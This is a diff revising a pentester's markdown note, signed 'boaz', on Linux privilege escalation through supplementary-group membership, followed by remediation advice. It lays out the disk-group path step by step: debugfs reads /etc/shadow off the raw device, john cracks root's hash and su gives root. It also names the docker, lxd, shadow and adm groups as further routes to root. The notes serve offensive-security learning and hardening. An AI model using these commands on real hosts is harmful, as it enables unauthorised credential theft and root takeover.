@@ -1,37 +1,34 @@
-# Privilege Escalation — Supplementary-Group Abuse
+# Supplementary-Group Abuse
 
-Observed on 1 host. Membership in a powerful supplementary group granted indirect root
-without any sudo rights.
+Membership in a powerful group is root by another name — and `sudo -l` won't show it. Check
+`id` the moment I land. 1 box.
 
-## Pattern exploited
+```bash
+id            # watch for: disk, docker, lxd, adm, shadow, video
+```
 
-- **`disk` group → raw filesystem read.** A user in the `disk` group could access the raw
-  block device with `debugfs`, reading `/etc/shadow` directly off the device (bypassing
-  file permissions), cracking the root hash offline, and authenticating via `su`.
+## The one I hit: `disk` → raw filesystem read
 
-  ```bash
-  id                       # reveals 'disk' (or docker, lxd, adm, shadow...) membership
-  debugfs /dev/sdaX        # read arbitrary files, e.g. /etc/shadow, off the raw device
-  ```
+The `disk` group let me read the raw block device with `debugfs` and pull `/etc/shadow`
+straight off it, bypassing file permissions — then crack root offline:
 
-Other high-risk groups to check: `docker` / `lxd` (container → host root), `adm` (log
-access), `shadow` (hash access), `video`/`disk` (raw device access).
+```bash
+debugfs /dev/sda1
+# debugfs:  cat /etc/shadow        → copy root's hash
+john --wordlist=/usr/share/wordlists/rockyou.txt root.hash
+su root
+```
 
-## Lesson learned
+Other group → root paths worth knowing: `docker`/`lxd` (mount the host, container → host
+root), `shadow` (read hashes), `adm` (read logs/secrets).
 
-Check `id`/`groups` immediately after landing a shell. An unusual group is a self-contained
-escalation path that `sudo -l` will not reveal.
+## Root cause & fix
 
-## Root cause
+A user placed in a group whose powers equal root (raw device, container control), usually
+for convenience.
 
-A user or service account placed in a privileged group whose powers (raw device access,
-container control) are equivalent to root, usually for convenience.
+**Fix (blue team):** treat `disk`/`docker`/`lxd`/`shadow` membership as granting root —
+don't assign it without need; audit group membership; use rootless/brokered container
+access; strong `/etc/shadow` hashing.
 
-## Defensive remediation
-
-- **Don't add users to powerful groups** (`disk`, `docker`, `lxd`, `shadow`, `adm`) unless
-  strictly required; treat membership as granting root.
-- **Audit group membership** regularly and remove unexplained entries.
-- Where container management is needed, use rootless modes or a brokered, audited interface
-  rather than direct `docker`/`lxd` group access.
-- Protect `/etc/shadow` with strong hashing so an offline leak isn't trivially cracked.
+*— boaz*
